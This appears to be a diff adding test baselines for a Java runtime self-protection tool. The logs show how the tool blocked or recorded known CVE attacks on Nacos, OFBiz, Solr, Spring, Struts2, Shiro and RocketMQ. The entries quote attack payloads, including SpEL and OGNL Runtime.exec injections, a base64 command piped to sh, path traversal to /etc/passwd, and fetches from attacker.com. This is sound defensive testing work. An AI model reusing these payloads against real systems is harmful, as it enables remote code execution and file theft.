+attacks/nacos-2021-29441-java8: 95 of 505 operations, 73 kinds, notices 97 breakages
+  Connect ALLOW 14, Database ALLOW 2, Evaluate ALLOW 1, Include ALLOW 1, Load ALLOW 4, Query ALLOW 13, Resolve ALLOW 3, Serve ALLOW 7, UseFile ALLOW 50
+
+attacks/nacos-2021-29442-java8: 119 of 1808 operations, 84 kinds, notices 305 breakages
+  Connect ALLOW 15, Database ALLOW 2, Evaluate ALLOW 1, Include ALLOW 1, Load ALLOW 4, Query ALLOW 16, Query BLOCK 2, Query RECORD 6, Resolve ALLOW 3, Serve ALLOW 7, UseFile ALLOW 62
+  1 x Connect tcp for NOT_KNOWN NEAR | ALLOW CONNECT_PRIVATE OUTSIDE | io.grpc.netty.shaded.io.netty.channel.epoll.AbstractEpollChannel
+      [tcp://N.17.0.2:N]
+      decided by: N.17.0.2:N
+  2 x Query SQL for NOT_KNOWN NEAR | BLOCK LOAD_CODE OUTSIDE | org.springframework.jdbc.core.JdbcTemplate
+      [CALL sqlj.install_jar('/tmp/FnmVKuRc.jar', 'NACOS.FnmVKuRc', 0)]
+      decided by: CALL sqlj.install_jar('/tmp/FnmVKuRc.jar', 'NACOS.FnmVKuRc', 0)
+  2 x Query SQL for NOT_KNOWN NEAR | RECORD QUERY_GRAMMAR OUTSIDE | com.zaxxer.hikari.pool.HikariProxyStatement
+      [CALL SYSCS_UTIL.SYSCS_EXPORT_QUERY_LOBS_TO_EXTFILE('values cast(X''NbNaNb9fNdNdNeNfNbNb9fNfcfeNdNdNeNf4dNeNe4d46f34dcccb4c4b2d2ed10d4b2d2ac...
+      decided by: CALL SYSCS_UTIL.SYSCS_EXPORT_QUERY_LOBS_TO_EXTFILE('values cast(X''NbNaNb9fNdNdN...
+  2 x Query SQL for NOT_KNOWN NEAR | RECORD QUERY_GRAMMAR OUTSIDE | org.apache.derby.impl.jdbc.EmbedStatement
+      [CALL SYSCS_UTIL.SYSCS_EXPORT_QUERY_LOBS_TO_EXTFILE('values cast(X''NbNaNb9fNdNdNeNfNbNb9fNfcfeNdNdNeNf4dNeNe4d46f34dcccb4c4b2d2ed10d4b2d2ac...
+      decided by: CALL SYSCS_UTIL.SYSCS_EXPORT_QUERY_LOBS_TO_EXTFILE('values cast(X''NbNaNb9fNdNdN...
+  2 x Query SQL for NOT_KNOWN NEAR | RECORD QUERY_GRAMMAR OUTSIDE | org.springframework.jdbc.core.JdbcTemplate
+      [CALL SYSCS_UTIL.SYSCS_EXPORT_QUERY_LOBS_TO_EXTFILE('values cast(X''NbNaNb9fNdNdNeNfNbNb9fNfcfeNdNdNeNf4dNeNe4d46f34dcccb4c4b2d2ed10d4b2d2ac...
+      decided by: CALL SYSCS_UTIL.SYSCS_EXPORT_QUERY_LOBS_TO_EXTFILE('values cast(X''NbNaNb9fNdNdN...
+
+attacks/neo4j-2021-34371-java8: 115 of 223 operations, 92 kinds, notices 150 breakages
+  Connect ALLOW 68, Create BLOCK 1, Load ALLOW 1, Resolve ALLOW 8, Serve ALLOW 2, UseFile ALLOW 35
+  1 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE |
+      [tcp://N.0.0.1:N]
+      decided by: N.0.0.1
+  1 x Create  for PEER HERE in OBJECTS | BLOCK CREATE_TYPE OUTSIDE |
+      [org.mozilla.javascript.NativeJavaObject]
+      decided by: org.mozilla.javascript.NativeJavaObject
+
+attacks/ofbiz-17.12.01-9496-java8: 245 of 6168 operations, 171 kinds, notices 146 breakages
+  Connect ALLOW 129, Create BLOCK 1, Database ALLOW 4, Include ALLOW 2, Load ALLOW 2, Query ALLOW 19, Resolve ALLOW 2, Serve ALLOW 1, UseFile ALLOW 85
+  1 x Create  for NOT_KNOWN NEAR in OBJECTS | BLOCK CREATE_TYPE CONTENT | org.apache.xmlrpc.parser.SerializableParser
+      [org.apache.commons.beanutils.BeanComparator]
+      decided by: org
+
+attacks/ofbiz-18.12.09-49070-java8: 264 of 5832 operations, 185 kinds, notices 142 breakages
+  Connect ALLOW 138, Create BLOCK 1, Database ALLOW 4, Include ALLOW 3, Load ALLOW 1, Query ALLOW 21, Resolve ALLOW 1, Serve ALLOW 1, UseFile ALLOW 94
+  1 x Create  for NOT_KNOWN NEAR in OBJECTS | BLOCK CREATE_TYPE CONTENT | org.apache.xmlrpc.parser.SerializableParser
+      [org.apache.commons.beanutils.BeanComparator]
+      decided by: org
+
+attacks/ofbiz-18.12.10-51467-java8: 354 of 8683 operations, 231 kinds, notices 231 breakages
+  Connect ALLOW 175, Database ALLOW 4, Evaluate ALLOW 21, Evaluate RECORD 2, Include ALLOW 3, Load ALLOW 1, Query ALLOW 33, Resolve ALLOW 1, Serve ALLOW 1, Start ALLOW 1, UseFile ALLOW 112
+  2 x Evaluate SCRIPT for NOT_KNOWN NEAR in SCRIPT | RECORD WRITE_CODE OUTSIDE | groovy.lang.GroovyShell
+      [throw new Exception('id'.execute().text);]
+      decided by: throw new Exception('id'.execute().text);
+
+attacks/ofbiz-18.12.14-38856-java8: 357 of 8677 operations, 233 kinds, notices 231 breakages
+  Connect ALLOW 176, Database ALLOW 4, Evaluate ALLOW 22, Evaluate RECORD 2, Include ALLOW 3, Load ALLOW 1, Query ALLOW 34, Resolve ALLOW 1, Serve ALLOW 1, Start ALLOW 1, UseFile ALLOW 112
+  2 x Evaluate SCRIPT for NOT_KNOWN NEAR in SCRIPT | RECORD WRITE_CODE OUTSIDE | groovy.lang.GroovyShell
+      [throw new Exception('id'.\uNxecute().text);]
+      decided by: throw new Exception('id'.\uNxecute().text);
+
+attacks/ofbiz-18.12.15-45195-java8: 358 of 8644 operations, 240 kinds, notices 354 breakages
+  Connect ALLOW 177, Database ALLOW 4, Evaluate ALLOW 20, Evaluate BLOCK 1, Include ALLOW 3, Load ALLOW 1, Query ALLOW 33, Resolve ALLOW 4, Serve ALLOW 1, UseFile ALLOW 113, UseFile BLOCK 1
+  1 x Connect http for NOT_KNOWN NEAR in SCRIPT | ALLOW CONNECT_PRIVATE OUTSIDE | org.apache.ofbiz.base.util.UtilXml
+      [http://attacker.com:N/rceschema.xml?v=protected]
+      decided by: http://attacker.com:N/rceschema.xml?v=protected
+  1 x Connect http for NOT_KNOWN NEAR in SCRIPT | ALLOW CONNECT_PRIVATE OUTSIDE | org.apache.ofbiz.datafile.RecordIterator
+      [http://attacker.com:N/rcereport.csv?v=protected]
+      decided by: http://attacker.com:N/rcereport.csv?v=protected
+  1 x Evaluate SCRIPT for NOT_KNOWN NEAR in SCRIPT | BLOCK WRITE_CODE OUTSIDE | groovy.lang.GroovyClassLoader
+      [/* * Licensed to the Apache Software Foundation (ASF) under one * or more contributor license agreements. See the NOTICE file * distributed...
+      decided by:  if (
+  1 x UseFile WRITE for NOT_KNOWN NEAR in SCRIPT | BLOCK WRITE_RUNNABLE OUTSIDE | org.apache.ofbiz.datafile.DataFile
+      [./applications/accounting/webapp/accounting/index.jsp, .jsp]
+      decided by: ./applications/accounting/webapp/accounting/index.jsp
+
+attacks/ofbiz-18.12.15-45507-java8: 347 of 8583 operations, 234 kinds, notices 315 breakages
+  Connect ALLOW 173, Database ALLOW 4, Evaluate ALLOW 16, Evaluate RECORD 1, Include ALLOW 3, Load ALLOW 1, Query ALLOW 33, Resolve ALLOW 2, Serve ALLOW 1, Start BLOCK 1, UseFile ALLOW 112
+  1 x Connect http for NOT_KNOWN NEAR | ALLOW CONNECT_PRIVATE OUTSIDE | org.apache.ofbiz.base.util.UtilXml
+      [http://attacker.com:N/payload.xml]
+      decided by: http://attacker.com:N/payload.xml
+  1 x Evaluate SCRIPT for NOT_KNOWN NEAR | RECORD WRITE_CODE OUTSIDE | groovy.lang.GroovyClassLoader
+      ['touch /tmp/ohmyrasp-ofbizN-success'.execute();]
+      decided by: 'touch /tmp/ohmyrasp-ofbizN-success'.execute();
+  1 x Start touch for NOT_KNOWN NEAR in SCRIPT from outside | BLOCK START_PROGRAM OUTSIDE | org.codehaus.groovy.runtime.ProcessGroovyMethods
+      [touch, /tmp/ohmyrasp-ofbizN-success]
+      decided by: touch
+
+attacks/openfire-4.7.4-java17: 127 of 430 operations, 94 kinds, notices 157 breakages
+  Connect ALLOW 36, Database ALLOW 4, Evaluate ALLOW 1, Query ALLOW 32, Serve ALLOW 7, Serve BLOCK 1, UseFile ALLOW 46
+  1 x Serve CLIENT for NOT_KNOWN NEAR | BLOCK MISLEAD_CHECK OUTSIDE | org.eclipse.jetty.servlet.FilterHolder
+      [/setup/setup-s/%uNe%uNe/%uNe%uNe/user-create.jsp]
+      decided by: /setup/setup-s/%uNe%uNe/%uNe%uNe/user-create.jsp
+
+attacks/opentsdb-25826: 210 of 380 operations, 161 kinds, notices 201 breakages
+  Connect ALLOW 105, Load ALLOW 2, Resolve ALLOW 16, Start ALLOW 8, UseFile ALLOW 78, UseFile BLOCK 1
+  1 x Load LIBRARY in SCRIPT | ALLOW LOAD_CODE CONTENT | com.kenai.jffi.internal.StubLoader
+      [/tmp/jffiN.so]
+      decided by: /tmp/jffiN.so
+  1 x Start setsid in SCRIPT | ALLOW START_PROGRAM CONTENT | org.apache.hadoop.util.Shell
+      [setsid, bash, -c, echo $$]
+      decided by: bash
+  2 x Start sh in SCRIPT | ALLOW START_PROGRAM CONTENT | jline.internal.TerminalLineSettings
+      [sh, -c, stty -g < /dev/tty]
+      decided by: sh
+  1 x UseFile LIST in SCRIPT | ALLOW READ_PRIVATE CONTENT | jnr.ffi.LibraryLoader
+      [/etc/ld.so.conf.d]
+      decided by: /etc/ld.so.conf.d
+  1 x UseFile READ in SCRIPT | ALLOW READ_PRIVATE CONTENT | jline.console.ConsoleKeys
+      [/etc/inputrc]
+      decided by: /etc/inputrc
+  1 x UseFile READ in SCRIPT | ALLOW READ_PRIVATE CONTENT | jline.internal.Configuration
+      [/root/.jline.rc]
+      decided by: /root/.jline.rc
+  2 x UseFile READ in SCRIPT | ALLOW READ_PRIVATE CONTENT | jnr.ffi.LibraryLoader
+      [/etc/ld.so.conf]
+      decided by: /etc/ld.so.conf
+  1 x UseFile READ in SCRIPT | ALLOW READ_PRIVATE CONTENT | org.apache.hadoop.security.authentication.util.KerberosUtil
+      [/etc/krb5.conf]
+      decided by: /etc/krb5.conf
+  1 x UseFile WRITE UNSERVED | BLOCK KNOWN_ATTACK UNKNOWN | net.opentsdb.graph.Plot
+      [/tmp/opentsdb/fNe.gnuplot, ;system "]
+      decided by: /tmp/opentsdb/fNe.gnuplot ;system "
+  1 x UseFile WRITE in SCRIPT | ALLOW WRITE_ELSEWHERE CONTENT | com.kenai.jffi.internal.StubLoader
+      [/tmp/jffiN.so]
+      decided by: /tmp/jffiN.so
+  2 x UseFile WRITE in SCRIPT | ALLOW WRITE_ELSEWHERE CONTENT | org.jruby.util.JRubyClassLoader
+      [/tmp/jruby-N/jrubyNjline-2.14.6.jar]
+      decided by: /tmp/jruby-N/jrubyNjline-2.14.6.jar
+
+attacks/opentsdb-35476: 210 of 380 operations, 161 kinds, notices 275 breakages
+  Connect ALLOW 105, Load ALLOW 2, Resolve ALLOW 16, Start ALLOW 8, UseFile ALLOW 78, UseFile BLOCK 1
+  1 x Load LIBRARY in SCRIPT | ALLOW LOAD_CODE CONTENT | com.kenai.jffi.internal.StubLoader
+      [/tmp/jffiN.so]
+      decided by: /tmp/jffiN.so
+  1 x Start setsid in SCRIPT | ALLOW START_PROGRAM CONTENT | org.apache.hadoop.util.Shell
+      [setsid, bash, -c, echo $$]
+      decided by: bash
+  2 x Start sh in SCRIPT | ALLOW START_PROGRAM CONTENT | jline.internal.TerminalLineSettings
+      [sh, -c, stty -g < /dev/tty]
+      decided by: sh
+  1 x UseFile LIST in SCRIPT | ALLOW READ_PRIVATE CONTENT | jnr.ffi.LibraryLoader
+      [/etc/ld.so.conf.d]
+      decided by: /etc/ld.so.conf.d
+  1 x UseFile READ in SCRIPT | ALLOW READ_PRIVATE CONTENT | jline.console.ConsoleKeys
+      [/etc/inputrc]
+      decided by: /etc/inputrc
+  1 x UseFile READ in SCRIPT | ALLOW READ_PRIVATE CONTENT | jline.internal.Configuration
+      [/root/.jline.rc]
+      decided by: /root/.jline.rc
+  2 x UseFile READ in SCRIPT | ALLOW READ_PRIVATE CONTENT | jnr.ffi.LibraryLoader
+      [/etc/ld.so.conf]
+      decided by: /etc/ld.so.conf
+  1 x UseFile READ in SCRIPT | ALLOW READ_PRIVATE CONTENT | org.apache.hadoop.security.authentication.util.KerberosUtil
+      [/etc/krb5.conf]
+      decided by: /etc/krb5.conf
+  1 x UseFile WRITE UNSERVED for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | net.opentsdb.graph.Plot
+      [/tmp/opentsdb/2d39edbd.gnuplot, yrange [0:system(]
+      decided by: [0:system(
+  1 x UseFile WRITE in SCRIPT | ALLOW WRITE_ELSEWHERE CONTENT | com.kenai.jffi.internal.StubLoader
+      [/tmp/jffiN.so]
+      decided by: /tmp/jffiN.so
+  2 x UseFile WRITE in SCRIPT | ALLOW WRITE_ELSEWHERE CONTENT | org.jruby.util.JRubyClassLoader
+      [/tmp/jruby-N/jrubyNjline-2.14.6.jar]
+      decided by: /tmp/jruby-N/jrubyNjline-2.14.6.jar
+
+attacks/rmi-codebase-java8: 13 of 15 operations, 9 kinds, notices 142 breakages
+  Connect ALLOW 3, Load BLOCK 1, Resolve ALLOW 3, UseFile ALLOW 6
+  1 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE |
+      [tcp://N.0.0.1:N]
+      decided by: N.0.0.1
+  1 x Load  for PEER HERE in OBJECTS | BLOCK LOAD_CODE OUTSIDE |
+      [http://N.0.0.1:N/]
+      decided by: http://N.0.0.1:N/
+
+attacks/rmi-registry-bypass-java8: 9 of 9 operations, 6 kinds, notices 139 breakages
+  Connect ALLOW 3, Create BLOCK 1, Resolve ALLOW 3, UseFile ALLOW 2
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE |
+      [tcp://N.0.0.1:N]
+      decided by: N.0.0.1
+  1 x Create  for PEER HERE in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | org.apache.commons.collections.map.LazyMap
+      [java.lang.Runtime]
+      decided by: java.lang.
+
+attacks/rmi-registry-direct-java8: 8 of 8 operations, 6 kinds, notices 139 breakages
+  Connect ALLOW 2, Create BLOCK 1, Resolve ALLOW 3, UseFile ALLOW 2
+  1 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE |
+      [tcp://N.0.0.1:N]
+      decided by: N.0.0.1
+  1 x Create  for PEER HERE in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | org.apache.commons.collections.map.LazyMap
+      [java.lang.Runtime]
+      decided by: java.lang.
+
+attacks/rocketmq-2023-33246-java8: 109 of 173 operations, 81 kinds, notices 130 breakages
+  Connect ALLOW 37, Load ALLOW 3, Resolve ALLOW 8, Start BLOCK 1, UseFile ALLOW 60
+  1 x Start sh for PEER NEAR | BLOCK RUN_SCRIPT OUTSIDE | org.apache.rocketmq.broker.filtersrv.FilterServerUtil
+      [sh, -c, $@|sh, ., echo, echo, "dG91Y2ggL3RtcC9vaG15cmFzcC1yb2NrZXRtcTMzMjQ2LXN1Y2Nlc3M="|base64, -d|sh, -i;/bin/startfsrv.sh, -c, /rocketmq...
+      decided by: $@|sh
+
+attacks/rocketmq-2023-37582-java8: 44 of 48 operations, 33 kinds, notices 116 breakages
+  Connect ALLOW 17, Load ALLOW 1, Resolve ALLOW 2, UseFile ALLOW 23, UseFile BLOCK 1
+  1 x UseFile WRITE for PEER NEAR | BLOCK WRITE_ELSEWHERE OUTSIDE | org.apache.rocketmq.common.utils.IOTinyUtils
+      [/tmp/../tmp/ohmyrasp-rocketmqN-success.sh]
+      decided by: /tmp/../tmp/ohmyrasp-rocketmqN-success.sh
+
+attacks/shiro-1.0.0-java8: 22 of 32 operations, 17 kinds, notices 104 breakages
+  Connect ALLOW 1, Load ALLOW 2, Serve ALLOW 2, Serve BLOCK 1, UseFile ALLOW 16
+  1 x Serve CLIENT for NOT_KNOWN NEAR | BLOCK MISLEAD_CHECK OUTSIDE | org.apache.catalina.core.StandardHostValve
+      [/./admin]
+      decided by: /./admin
+
+attacks/shiro-1.5.1-java8: 28 of 50 operations, 20 kinds, notices 127 breakages
+  Connect ALLOW 3, Evaluate ALLOW 6, Load ALLOW 2, Serve ALLOW 2, Serve BLOCK 1, UseFile ALLOW 14
+  1 x Serve CLIENT for NOT_KNOWN NEAR | BLOCK MISLEAD_CHECK OUTSIDE | org.apache.catalina.core.StandardHostValve
+      [/xxx/..;/admin/]
+      decided by: /xxx/..;/admin/
+
+attacks/shiro-2016-4437-java8: 26 of 36 operations, 20 kinds, notices 88 breakages
+  Connect ALLOW 3, Create BLOCK 1, Load ALLOW 2, Serve ALLOW 4, UseFile ALLOW 16
+  1 x Create  for NOT_KNOWN NEAR in OBJECTS | BLOCK CREATE_TYPE CONTENT | org.apache.shiro.io.DefaultSerializer
+      [org.apache.commons.beanutils.BeanComparator]
+      decided by: org.apache.commons.beanutils.BeanComparator
+
+attacks/skywalking-8.3.0-java8: 114 of 831 operations, 85 kinds, notices 163 breakages
+  Connect ALLOW 69, Database ALLOW 2, Query ALLOW 20, Query BLOCK 1, Resolve ALLOW 2, Serve ALLOW 2, UseFile ALLOW 18
+  1 x Query SQL for NOT_KNOWN NEAR | BLOCK QUERY_GRAMMAR OUTSIDE | org.apache.skywalking.oap.server.library.client.jdbc.hikaricp.JDBCHikariCPClient
+      [select count(1) total from (select 1 from sqli/**/where/**/1=1-- where 1=1 )]
+      decided by: sqli/**/where/**/1=1--
+
+attacks/solr-2017-12629-rce-java8: 113 of 705 operations, 80 kinds, notices 143 breakages
+  Connect ALLOW 39, Query ALLOW 8, Resolve ALLOW 1, Serve ALLOW 2, Start ALLOW 1, UseFile ALLOW 62
+
+attacks/solr-2017-12629-xxe-java8: 99 of 627 operations, 70 kinds, notices 136 breakages
+  Connect ALLOW 38, Include BLOCK 1, Query ALLOW 8, Resolve ALLOW 1, Serve ALLOW 2, UseFile ALLOW 49
+  1 x Include  for NOT_KNOWN NEAR in DOCUMENT from outside | BLOCK READ_PRIVATE OUTSIDE | org.apache.lucene.queryparser.xml.CoreParser
+      [jar:file:///opt/solr/server/solr-webapp/webapp/WEB-INF/lib/lucene-queryparser-7.0.1.jar!/org/apache/lucene/queryparser/xml/LuceneCoreQuery....
+      decided by: jar:file:///opt/solr/server/solr-webapp/webapp/WEB-INF/lib/lucene-queryparser-7....
+
+attacks/solr-2019-0193-java8: 121 of 744 operations, 85 kinds, notices 180 breakages
+  Connect ALLOW 50, Evaluate RECORD 1, Query ALLOW 8, Resolve ALLOW 2, Serve ALLOW 2, Start BLOCK 1, UseFile ALLOW 57
+  1 x Evaluate SCRIPT for NOT_KNOWN NEAR | RECORD WRITE_CODE OUTSIDE | org.apache.solr.handler.dataimport.ScriptTransformer
+      [function poc(){ java.lang.Runtime.getRuntime().exec("touch /tmp/ohmyrasp-solrN-success"); }]
+      decided by: function poc(){ java.lang.Runtime.getRuntime().exec("touch /tmp/ohmyrasp-solrN-s...
+  1 x Start touch for NOT_KNOWN NEAR in SCRIPT from outside | BLOCK START_PROGRAM OUTSIDE | jdk.nashorn.internal.scripts.Script
+      [touch, /tmp/ohmyrasp-solrN-success]
+      decided by: touch
+
+attacks/solr-2019-17558-java8: 121 of 752 operations, 85 kinds, notices 174 breakages
+  Assign ALLOW 2, Connect ALLOW 55, Query ALLOW 7, Resolve ALLOW 2, Serve ALLOW 2, Start BLOCK 1, UseFile ALLOW 52
+  1 x Start cat for NOT_KNOWN NEAR | BLOCK START_PROGRAM OUTSIDE | org.apache.velocity.util.introspection.UberspectImpl
+      [cat, /etc/passwd]
+      decided by: cat
+
+attacks/solr-remotestreaming-java8: 115 of 770 operations, 85 kinds, notices 184 breakages
+  Assign ALLOW 1, Connect ALLOW 57, Query ALLOW 3, Resolve ALLOW 1, Serve ALLOW 2, UseFile ALLOW 50, UseFile BLOCK 1
+  1 x UseFile READ for NOT_KNOWN NEAR | BLOCK READ_PRIVATE OUTSIDE | org.apache.solr.common.util.ContentStreamBase
+      [/etc/passwd]
+      decided by: /etc/passwd
+
+attacks/spark-unacc-java8: 45 of 56 operations, 35 kinds, notices 83 breakages
+  Connect ALLOW 34, Resolve ALLOW 3, Serve ALLOW 2, Start ALLOW 1, UseFile ALLOW 5
+
+attacks/spring-boot-jetty-3.2.4-java17: 21 of 81 operations, 16 kinds, notices 157 breakages
+  Connect ALLOW 2, Resolve ALLOW 1, Serve ALLOW 6, UseFile ALLOW 11, UseFile BLOCK 1
+  1 x UseFile READ for NOT_KNOWN NEAR | BLOCK READ_PRIVATE OUTSIDE | org.eclipse.jetty.util.resource.Resource
+      [/tmp/jetty-docbase.N.N/../../../../../../../etc/passwd]
+      decided by: /etc/passwd
+
+attacks/spring-cloud-function-3.2.2-java8: 22 of 22 operations, 19 kinds, notices 119 breakages
+  Connect ALLOW 3, Evaluate BLOCK 1, Load ALLOW 1, Resolve ALLOW 2, UseFile ALLOW 15
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | org.springframework.expression.spel.standard.SpelExpression
+      [T(java.lang.Runtime).getRuntime().exec("touch /tmp/ohmyrasp-springN-success")]
+      decided by: T(java.lang.Runtime).getRuntime().exec("touch /tmp/ohmyrasp-springN-success")
+
+attacks/spring-cloud-gateway-3.1.0-java8: 25 of 25 operations, 22 kinds, notices 114 breakages
+  Connect ALLOW 4, Evaluate BLOCK 1, Load ALLOW 1, Resolve ALLOW 2, UseFile ALLOW 17
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | org.springframework.expression.spel.standard.SpelExpression
+      [T(java.lang.Runtime).getRuntime().exec(new String[]{"sh","-c","id > /tmp/ohmyrasp-springN-success"})]
+      decided by: T(java.lang.Runtime).getRuntime().exec(new String[]{"sh","-c","id > /tmp/ohmyras...
+
+attacks/spring-data-commons-2.0.5-java8: 57 of 90 operations, 38 kinds, notices 154 breakages
+  Assign ALLOW 1, Connect ALLOW 2, Database ALLOW 1, Evaluate ALLOW 6, Evaluate BLOCK 1, Query ALLOW 26, Serve ALLOW 3, UseFile ALLOW 17
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | org.springframework.expression.spel.standard.SpelExpression
+      [username[#this.getClass().forName("java.lang.Runtime").getRuntime().exec("touch /tmp/ohmyrasp-springN-success")]]
+      decided by: username[#this.getClass().forName("java.lang.Runtime").getRuntime().exec("touch ...
+
+attacks/spring-messaging-5.0.4-java8: 21 of 33 operations, 16 kinds, notices 132 breakages
+  Connect ALLOW 2, Evaluate BLOCK 1, Resolve ALLOW 2, Serve ALLOW 2, UseFile ALLOW 14
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | org.springframework.expression.spel.standard.SpelExpression
+      [T(java.lang.Runtime).getRuntime().exec('touch /tmp/ohmyrasp-springN-success')]
+      decided by: T(java.lang.Runtime).getRuntime().exec('touch /tmp/ohmyrasp-springN-success')
+
+attacks/spring-rest-data-2.6.6-java8: 43 of 80 operations, 33 kinds, notices 148 breakages
+  Connect ALLOW 3, Database ALLOW 2, Evaluate BLOCK 1, Load ALLOW 1, Query ALLOW 16, Serve ALLOW 1, UseFile ALLOW 19
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | org.springframework.expression.spel.standard.SpelExpression
+      [T(java.lang.Runtime).getRuntime().exec(new java.lang.String(new byte[]{47,N,N,N,47,98,N,N,47,N,N,N,99,N,32,47,N,N,N,47,N,N,N,N,N,97,N,N,45,...
+      decided by: T(java.lang.Runtime).getRuntime().exec(new java.lang.String(new byte[]{47,N,N,N,...
+
+attacks/spring-security-5.6.3-java8: 33 of 43 operations, 25 kinds, notices 113 breakages
+  Connect ALLOW 5, Evaluate ALLOW 2, Load ALLOW 2, Serve ALLOW 4, Serve BLOCK 2, UseFile ALLOW 18
+  2 x Serve CLIENT for NOT_KNOWN NEAR | BLOCK MISLEAD_CHECK OUTSIDE | org.apache.catalina.core.StandardHostValve
+      [/admin/%0atest]
+      decided by: /admin/%0atest
+
+attacks/spring-security-oauth2-2.0.8-java8: 34 of 45 operations, 30 kinds, notices 186 breakages
+  Connect ALLOW 4, Evaluate ALLOW 3, Evaluate RECORD 1, Serve ALLOW 9, Start BLOCK 1, UseFile ALLOW 16
+  1 x Evaluate EXPRESSION for LET_IN NEAR in EXPRESSION | RECORD WRITE_CODE OUTSIDE | org.springframework.expression.spel.standard.SpelExpression
+      [T(java.lang.Runtime).getRuntime().exec(T(java.lang.Character).toString(N).concat(T(java.lang.Character).toString(N)).concat(T(java.lang.Cha...
+      decided by: T(java.lang.Runtime).getRuntime().exec(T(java.lang.Character).toString(N).concat...
+  1 x Start touch for LET_IN NEAR in EXPRESSION from outside | BLOCK START_PROGRAM OUTSIDE | org.springframework.expression.spel.support.ReflectiveMethodExecutor
+      [touch, /tmp/ohmyrasp-springN-success]
+      decided by: touch /tmp/ohmyrasp-springN-success
+
+attacks/spring-webmvc-5.3.17-java11: 116 of 252 operations, 85 kinds, notices 135 breakages
+  Assign BLOCK 1, Connect ALLOW 46, Evaluate ALLOW 2, Include ALLOW 2, Resolve ALLOW 1, Serve ALLOW 5, UseFile ALLOW 59
+  1 x Assign  for NOT_KNOWN NEAR | BLOCK CHANGE_SETTINGS OUTSIDE | org.apache.catalina.core.StandardHostValve
+      [class.module.classLoader.resources.context.parent.pipeline.first.pattern]
+      decided by: class.module.classLoader.resources.context.parent.pipeline.first.pattern
+
+attacks/struts2-s2-001-java8: 116 of 204 operations, 86 kinds, notices 164 breakages
+  Connect ALLOW 51, Evaluate ALLOW 9, Evaluate BLOCK 1, Include ALLOW 1, Resolve ALLOW 1, Serve ALLOW 7, UseFile ALLOW 46
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | ognl.Ognl
+      [(new java.lang.ProcessBuilder(new java.lang.String[]{"touch","/tmp/ohmyrasp-sN-success"})).start()]
+      decided by: (new java.lang.ProcessBuilder(new java.lang.String[]{"touch","/tmp/ohmyrasp-sN-s...
+
+attacks/struts2-s2-005-java8: 122 of 246 operations, 87 kinds, notices 190 breakages
+  Assign ALLOW 4, Connect ALLOW 51, Evaluate ALLOW 8, Evaluate BLOCK 3, Resolve ALLOW 1, Serve ALLOW 6, UseFile ALLOW 49
+  2 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION from outside | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [(aaaa)(('\uNcontext[\'xwork.MethodAccessor.denyMethodExecution\']\uNd\uNvccc')(\uNvccc\uNdnew java.lang.Boolean("false")))]
+      decided by: (aaaa)(('\uNcontext[\'xwork.MethodAccessor.denyMethodExecution\']\uNd\uNvccc')(\...
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION from outside | BLOCK WRITE_CODE OUTSIDE | ognl.Ognl
+      [#_memberAccess['allowStaticMethodAccess']]
+      decided by: #_memberAccess['allowStaticMethodAccess']
+
+attacks/struts2-s2-007-java8: 120 of 222 operations, 85 kinds, notices 153 breakages
+  Connect ALLOW 51, Evaluate ALLOW 13, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 7, UseFile ALLOW 47
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      ['' + (#_memberAccess["allowStaticMethodAccess"]=true,#foo=new java.lang.Boolean("false"),#context["xwork.MethodAccessor.denyMethodExecution...
+      decided by: ' + (#_memberAccess["allowStaticMethodAccess"]=true,#foo=new java.lang.Boolean("...
+
+attacks/struts2-s2-008-java8: 110 of 204 operations, 82 kinds, notices 158 breakages
+  Connect ALLOW 49, Evaluate ALLOW 7, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 6, UseFile ALLOW 46
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [(#_memberAccess["allowStaticMethodAccess"]=true,#foo=new java.lang.Boolean("false"),#context["xwork.MethodAccessor.denyMethodExecution"]=#f...
+      decided by: (#_memberAccess["allowStaticMethodAccess"]=true,#foo=new java.lang.Boolean("fals...
+
+attacks/struts2-s2-009-java8: 172 of 1546 operations, 113 kinds, notices 209 breakages
+  Assign ALLOW 2, Connect ALLOW 65, Evaluate ALLOW 14, Evaluate BLOCK 1, Include ALLOW 2, Load ALLOW 3, Resolve ALLOW 1, Serve ALLOW 13, UseFile ALLOW 71
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION from outside | BLOCK WRITE_CODE OUTSIDE | ognl.Ognl
+      [(#context["xwork.MethodAccessor.denyMethodExecution"]=new java.lang.Boolean(false),#_memberAccess["allowStaticMethodAccess"]=new java.lang....
+      decided by: (#context["xwork.MethodAccessor.denyMethodExecution"]=new java.lang.Boolean(fals...
+
+attacks/struts2-s2-012-java8: 113 of 208 operations, 80 kinds, notices 155 breakages
+  Connect ALLOW 51, Evaluate ALLOW 11, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 2, UseFile ALLOW 47
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION from outside | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
